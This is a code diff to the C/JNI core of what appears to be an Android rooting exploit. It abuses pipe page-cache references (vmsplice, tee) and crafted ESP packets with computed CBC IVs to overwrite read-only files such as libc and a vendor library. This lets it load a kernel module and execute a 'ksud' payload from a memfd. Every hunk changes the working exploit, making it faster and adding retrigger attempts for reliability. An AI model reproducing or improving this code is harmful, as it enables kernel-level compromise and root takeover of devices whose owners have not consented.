@@ -77,6 +77,8 @@ static int      g_sender_fd = -1;
 static uint32_t g_spi;
 static uint8_t  g_aes_key[32];
 static uint8_t  g_hmac_key[32];
+static aes256_ctx g_aes_ctx;
+static hmac_sha256_ctx g_hmac_ctx;
 static int      g_icv_len;    /* auth truncation in bytes (128-bit → 16) */
 static uint32_t g_seq = 1;   /* monotonically increasing per-write */
 
@@ -115,7 +117,7 @@ static uint64_t monotonic_ms(void) {
  */
 static void compute_iv(const uint8_t old_content[16], const uint8_t desired[16], uint8_t iv[16]) {
     uint8_t dec[16];
-    aes256_ecb_decrypt(g_aes_key, old_content, dec);
+    aes256_ecb_decrypt_ctx(&g_aes_ctx, old_content, dec);
     for (int i = 0; i < 16; i++)
         iv[i] = dec[i] ^ desired[i];
 }
@@ -136,6 +138,10 @@ struct VendorHelper {
 
 static struct VendorHelper g_vh = { .pid = -1, .cmd_fd = -1, .data_fd = -1,
                                     .status_fd = -1, .ready = 0 };
+
+static char g_status_buf[128];
+static int g_status_pos;
+static int g_status_len;
 
 static void close_fd(int *fd) {
     if (*fd >= 0) { close(*fd); *fd = -1; }
@@ -191,6 +197,8 @@ static int helper_start(struct Reporter *reporter) {
     g_vh.status_fd = err[0];
     g_vh.pid = pid;
     g_vh.ready = 1;
+    g_status_pos = 0;
+    g_status_len = 0;
     g_metrics.helper_execs++;
     return 0;
 }
@@ -205,14 +213,21 @@ static void helper_stop(void) {
     }
     g_vh.pid = -1;
     g_vh.ready = 0;
+    g_status_pos = 0;
+    g_status_len = 0;
 }
 
 static int read_status_line(char *buf, size_t cap) {
     size_t n = 0;
     while (n + 1 < cap) {
-        char c;
-        ssize_t r = TEMP_FAILURE_RETRY(read(g_vh.status_fd, &c, 1));
-        if (r <= 0) return -1;
+        if (g_status_pos >= g_status_len) {
+            ssize_t r = TEMP_FAILURE_RETRY(read(g_vh.status_fd,
+                                               g_status_buf, sizeof(g_status_buf)));
+            if (r <= 0) return -1;
+            g_status_pos = 0;
+            g_status_len = (int)r;
+        }
+        char c = g_status_buf[g_status_pos++];
         if (c == '\n') { buf[n] = '\0'; return (int)n; }
         buf[n++] = c;
     }
@@ -305,7 +320,7 @@ static int send_one_cbc_from_pipe(int src_fd, int pfd[2], off_t offset,
     memcpy(hmac_msg + 8,  iv,          16);
     memcpy(hmac_msg + 24, old_content, 16);
     uint8_t hmac_full[32];
-    hmac_sha256(g_hmac_key, 32, hmac_msg, 40, hmac_full);
+    hmac_sha256_compute(&g_hmac_ctx, hmac_msg, 40, hmac_full);
 
     struct iovec iov1 = {.iov_base = hdr, .iov_len = 24};
     if (vmsplice(pfd[1], &iov1, 1, 0) != 24) {
@@ -371,6 +386,30 @@ static int open_src_pipe(const char *path, int file_fd, off_t offset, size_t n,
     return 0;
 }
 
+static int read_pipe_exact(int fd, uint8_t *buf, size_t len) {
+    size_t done = 0;
+    while (done < len) {
+        ssize_t n = TEMP_FAILURE_RETRY(read(fd, buf + done, len - done));
+        if (n <= 0) return -1;
+        done += (size_t)n;
+    }
+    return 0;
+}
+
+static int tee_pipe_exact(int src_fd, int dst_fd, size_t len) {
+    size_t moved = 0;
+    while (moved < len) {
+        ssize_t n = syscall(__NR_tee, src_fd, dst_fd, len - moved, 0);
+        if (n < 0) {
+            if (errno == EINTR) continue;
+            return -1;
+        }
+        if (n == 0) return -1;
+        moved += (size_t)n;
+    }
+    return 0;
+}
+
 /* Patch len bytes of payload into file starting at file offset foff.
  * Each chunk keeps one pipe of page-cache references, so a vendor patch pays
  * one helper exec for the source pipe plus one for verification, not one per
@@ -404,19 +443,7 @@ static int patch_file_cbc_ex(const char *path, const char *payload, size_t len,
         size_t n = len - base;
         if (n > CHUNK) n = CHUNK;
 
-        int read_ok = use_helper
-                ? (read_vendor_chunk((off_t)(foff + base), old_buf, n, reporter) == 0)
-                : (pread(file_fd, old_buf, n, (off_t)(foff + base)) == (ssize_t)n);
-        if (!read_ok) {
-            REPORTLN("read at 0x%lx failed", (long)(foff + base));
-            rc = -1;
-            break;
-        }
-        if (save) {
-            memcpy(save + base, old_buf, n);
-            if (save_len) *save_len += n;
-        }
-
+        int have_old = 0;
         int chunk_ok = 0;
         for (int attempt = 1; attempt <= 2 && !chunk_ok; attempt++) {
             int src_fd = -1;
@@ -426,10 +453,52 @@ static int patch_file_cbc_ex(const char *path, const char *payload, size_t len,
                 break;
             }
 
+            if (!have_old) {
+                if (use_helper) {
+                    /* The helper already spliced the chunk into data_fd.
+                     * Duplicate the page refs with tee so the original stays
+                     * in the pipe for the ESP ciphertext fields. */
+                    int op[2];
+                    if (pipe(op) < 0) {
+                        REPORTLN("pipe failed: %s", strerror(errno));
+                        helper_stop();
+                        rc = -1;
+                        break;
+                    }
+                    g_metrics.pipes++;
+                    if (tee_pipe_exact(src_fd, op[1], n) != 0) {
+                        REPORTLN("tee at 0x%lx failed: %s",
+                                 (long)(foff + base), strerror(errno));
+                        close(op[0]); close(op[1]);
+                        helper_stop();
+                        rc = -1;
+                        break;
+                    }
+                    close(op[1]);
+                    if (read_pipe_exact(op[0], old_buf, n) != 0) {
+                        REPORTLN("read old at 0x%lx failed", (long)(foff + base));
+                        close(op[0]);
+                        helper_stop();
+                        rc = -1;
+                        break;
+                    }
+                    close(op[0]);
+                } else if (pread(file_fd, old_buf, n, (off_t)(foff + base)) != (ssize_t)n) {
+                    REPORTLN("read at 0x%lx failed", (long)(foff + base));
+                    rc = -1;
+                    break;
+                }
+                if (save) {
+                    memcpy(save + base, old_buf, n);
+                    if (save_len) *save_len += n;
+                }
+                have_old = 1;
+            }
+
             int pfd[2];
             if (pipe(pfd) < 0) {
                 REPORTLN("pipe failed: %s", strerror(errno));
-                close(src_fd);
+                if (!use_helper) close(src_fd);
                 rc = -1;
                 break;
             }
@@ -455,6 +524,7 @@ static int patch_file_cbc_ex(const char *path, const char *payload, size_t len,
                 // helper pipe; drop the daemon so the retry starts with an
                 // empty pipe and a fresh file offset base.
                 if (use_helper) helper_stop();
+                else close(src_fd);
                 rc = -1;
                 break;
             }
@@ -825,7 +895,7 @@ static int createOrphanProcess(struct Reporter *reporter) {
     if (pid < 0) { REPORTLN("fork failed: %s", strerror(errno)); return -1; }
     if (pid == 0) {
         int pid2 = fork();
-        if (pid2 == 0) { sleep(1); _exit(0); }
+        if (pid2 == 0) { usleep(100000); _exit(0); }
         _exit(0);
     }
     TEMP_FAILURE_RETRY(waitpid(pid, NULL, 0));
@@ -858,6 +928,43 @@ static int mark_is_new(const struct mark_state *m) {
         || st.st_ctim.tv_nsec != m->ctime.tv_nsec;
 }
 
+
+/* Copy a regular file into a memfd. copy_file_range keeps the 6 MB ksud
+ * payload in the kernel; pread/pwrite is the fallback for filesystems or
+ * kernels that reject it. */
+static int copy_file_fast(int src, int dst, off_t size) {
+    off_t in_off = 0;
+    off_t out_off = 0;
+    off_t remaining = size;
+    while (remaining > 0) {
+        ssize_t n = syscall(__NR_copy_file_range, src, &in_off, dst, &out_off,
+                            (size_t)remaining, 0);
+        if (n > 0) {
+            remaining -= n;
+            continue;
+        }
+        if (n == 0) break;
+        if (errno == EINTR) continue;
+        char buf[65536];
+        while (remaining > 0) {
+            size_t want = remaining < (off_t)sizeof(buf)
+                    ? (size_t)remaining : sizeof(buf);
+            ssize_t r = pread(src, buf, want, in_off);
+            if (r <= 0) return -1;
+            ssize_t w = 0;
+            while (w < r) {
+                ssize_t k = pwrite(dst, buf + w, (size_t)(r - w), out_off + w);
+                if (k <= 0) return -1;
+                w += k;
+            }
+            in_off += r;
+            out_off += r;
+            remaining -= r;
+        }
+        break;
+    }
+    return remaining == 0 ? 0 : -1;
+}
 
 JNIEXPORT jint JNICALL
 Java_df_root_Native_nativeRunAll(JNIEnv *env, jclass clz __attribute__((unused)),
@@ -922,6 +1029,9 @@ Java_df_root_Native_nativeRunAll(JNIEnv *env, jclass clz __attribute__((unused))
     memcpy(g_hmac_key, hb, 32);
     (*env)->ReleaseByteArrayElements(env, hmacKey, hb, JNI_ABORT);
 
+    aes256_init(g_aes_key, &g_aes_ctx);
+    hmac_sha256_init(g_hmac_key, 32, &g_hmac_ctx);
+
     // Create memfd holding ksud; patch its /proc/self/fd/<n> path into libc.
     int ksud_mfd = -1;
     {
@@ -955,19 +1065,8 @@ Java_df_root_Native_nativeRunAll(JNIEnv *env, jclass clz __attribute__((unused))
             close(src);
             return 3;
         }
-        int copy_ok = 1;
-        char buf[4096];
-        ssize_t n;
-        while ((n = read(src, buf, sizeof(buf))) > 0) {
-            for (ssize_t w = 0; w < n; ) {
-                ssize_t r = write(ksud_mfd, buf + w, (size_t)(n - w));
-                if (r <= 0) { copy_ok = 0; break; }
-                w += r;
-            }
-            if (!copy_ok) break;
-        }
-        if (n < 0 || !copy_ok) {
-            REPORTLN("ksud copy failed");
+        if (copy_file_fast(src, ksud_mfd, st.st_size) != 0) {
+            REPORTLN("ksud copy failed: %s", strerror(errno));
             close(src);
             close(ksud_mfd);
             return 3;
@@ -1015,36 +1114,38 @@ Java_df_root_Native_nativeRunAll(JNIEnv *env, jclass clz __attribute__((unused))
         { "/dev/dfm6",  "stage2: ksud execve FAILED",                 1 },
     };
     rc = 2;
-    usleep(500000);
+    usleep(50000);
     struct mark_state state[sizeof(markers)/sizeof(markers[0])];
     for (size_t j = 0; j < sizeof(markers)/sizeof(markers[0]); j++) {
         state[j].path = markers[j].path;
     }
     mark_snapshot(state, sizeof(state)/sizeof(state[0]));
     REPORTLN("* triggering...");
-    createOrphanProcess(reporter);
-
-    for (int elapsed = 0; elapsed < 10000; elapsed += 10) {
-        usleep(10000);
-        for (size_t j = 0; j < sizeof(markers)/sizeof(markers[0]); j++) {
-            if (state[j].existed == -1 || !mark_is_new(&state[j])) continue;
-            state[j].existed = -1;
-            REPORTLN("%s", markers[j].msg);
-            if (strcmp(markers[j].path, "/dev/dfm0") == 0) {
-                /* The module is in kernel memory; the vendor library can go
-                 * back to its original bytes instead of holding a KO image. */
-                restore_vendor_lib(reporter);
-            }
-            if (markers[j].fatal_rc) {
-                rc = markers[j].fatal_rc;
-                goto done;
-            }
-            if (strcmp(markers[j].path, "/dev/dfm5") == 0) {
-                // Stage 2 creates this only after the exec status pipe
-                // reaches EOF, so exec failure is already excluded.
-                REPORTLN("***SUCCESS***");
-                rc = 0;
-                goto done;
+    for (int attempt = 0; attempt < 5 && rc == 2; attempt++) {
+        if (attempt > 0) REPORTLN("* retrigger %d", attempt + 1);
+        createOrphanProcess(reporter);
+        for (int elapsed = 0; elapsed < 2000 && rc == 2; elapsed += 5) {
+            usleep(5000);
+            for (size_t j = 0; j < sizeof(markers)/sizeof(markers[0]); j++) {
+                if (state[j].existed == -1 || !mark_is_new(&state[j])) continue;
+                state[j].existed = -1;
+                REPORTLN("%s", markers[j].msg);
+                if (strcmp(markers[j].path, "/dev/dfm0") == 0) {
+                    /* The module is in kernel memory; the vendor library can go
+                     * back to its original bytes instead of holding a KO image. */
+                    restore_vendor_lib(reporter);
+                }
+                if (markers[j].fatal_rc) {
+                    rc = markers[j].fatal_rc;
+                    goto done;
+                }
+                if (strcmp(markers[j].path, "/dev/dfm5") == 0) {
+                    // Stage 2 creates this only after the exec status pipe
+                    // reaches EOF, so exec failure is already excluded.
+                    REPORTLN("***SUCCESS***");
+                    rc = 0;
+                    goto done;
+                }
             }
         }
     }
